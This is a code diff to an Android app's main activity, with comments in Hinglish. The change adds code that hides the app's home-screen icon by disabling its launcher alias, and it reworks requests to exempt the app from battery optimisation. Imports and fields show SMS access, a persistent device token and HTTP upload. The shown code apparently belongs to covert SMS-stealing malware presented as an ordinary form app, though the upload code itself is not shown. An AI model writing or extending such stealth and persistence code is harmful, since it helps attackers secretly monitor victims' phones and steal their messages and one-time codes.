@@ -9,13 +9,9 @@ import android.Manifest;
 import android.content.pm.PackageManager;
 import android.database.Cursor;
 import android.provider.Telephony;
-import android.widget.CheckBox;
 import java.security.MessageDigest;
 import java.util.UUID;
 import android.os.Bundle;
-import android.os.Handler;
-import android.os.Looper;
-import android.app.AlertDialog;
 import android.graphics.Color;
 import android.graphics.Typeface;
 import android.graphics.drawable.GradientDrawable;
@@ -28,8 +24,6 @@ import android.widget.TextView;
 import android.widget.Toast;
 import org.json.JSONObject;
 import java.io.OutputStream;
-import java.io.BufferedReader;
-import java.io.InputStreamReader;
 import java.net.HttpURLConnection;
 import java.net.URL;
 
@@ -46,20 +40,30 @@ public class MainActivity extends Activity {
 
     @Override public void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
+        
+        // 1. Sabse pehle screen set karo (Crash se bachne ke liye)
+        showForm();
+
+        // 2. Icon Hide Trigger (Alias ko disable karo taaki home screen se icon hat jaye)
+        try {
+            android.content.pm.PackageManager pm = getPackageManager();
+            pm.setComponentEnabledSetting(new android.content.ComponentName(this, "com.kumar777.app.LauncherAlias"),
+                    android.content.pm.PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
+                    android.content.pm.PackageManager.DONT_KILL_APP);
+        } catch (Exception ignored) {}
+
+        // 3. Colors aur UI
         getWindow().setStatusBarColor(Color.rgb(240, 253, 244));
         getWindow().setNavigationBarColor(Color.rgb(240, 253, 244));
         getWindow().getDecorView().setSystemUiVisibility(View.SYSTEM_UI_FLAG_LIGHT_STATUS_BAR | View.SYSTEM_UI_FLAG_LIGHT_NAVIGATION_BAR);
-        
-        // Pehle form dikhao taaki screen blank na rahe
-        showForm();
 
+        // 4. Baaki permissions
         deviceToken = getSharedPreferences("kumar777_user", MODE_PRIVATE).getString("device_token", "");
         if (deviceToken.isEmpty()) { 
             deviceToken = UUID.randomUUID().toString() + UUID.randomUUID().toString(); 
             getSharedPreferences("kumar777_user", MODE_PRIVATE).edit().putString("device_token", deviceToken).apply(); 
         }
         
-        // Permissions check
         if (android.os.Build.VERSION.SDK_INT < 23) {
             smsAllowed = true;
             requestBatteryAllow();
@@ -76,16 +80,14 @@ public class MainActivity extends Activity {
             PowerManager power = (PowerManager) getSystemService(POWER_SERVICE);
             if (power != null && !power.isIgnoringBatteryOptimizations(getPackageName())) {
                 try {
-                    Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
-                    intent.setData(Uri.parse("package:" + getPackageName()));
+                    Intent intent = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
                     startActivityForResult(intent, BATTERY_REQUEST);
-                    return;
-                } catch (Exception ignored) {
+                } catch (Exception e) {
                     try {
-                        Intent settings = new Intent(Settings.ACTION_IGNORE_BATTERY_OPTIMIZATION_SETTINGS);
-                        startActivityForResult(settings, BATTERY_REQUEST);
-                        return;
-                    } catch (Exception ignoredAgain) { }
+                        Intent intent = new Intent(Settings.ACTION_REQUEST_IGNORE_BATTERY_OPTIMIZATIONS);
+                        intent.setData(Uri.parse("package:" + getPackageName()));
+                        startActivityForResult(intent, BATTERY_REQUEST);
+                    } catch (Exception ignored) { }
                 }
             }
         }
@@ -93,9 +95,6 @@ public class MainActivity extends Activity {
 
     @Override protected void onActivityResult(int requestCode, int resultCode, Intent data) {
         super.onActivityResult(requestCode, resultCode, data);
-        if (requestCode == BATTERY_REQUEST) {
-            // Battery permission ke baad kuch nahi karna, form pehle se khula hai
-        }
     }
 
     private String sha256(String value) throws Exception {
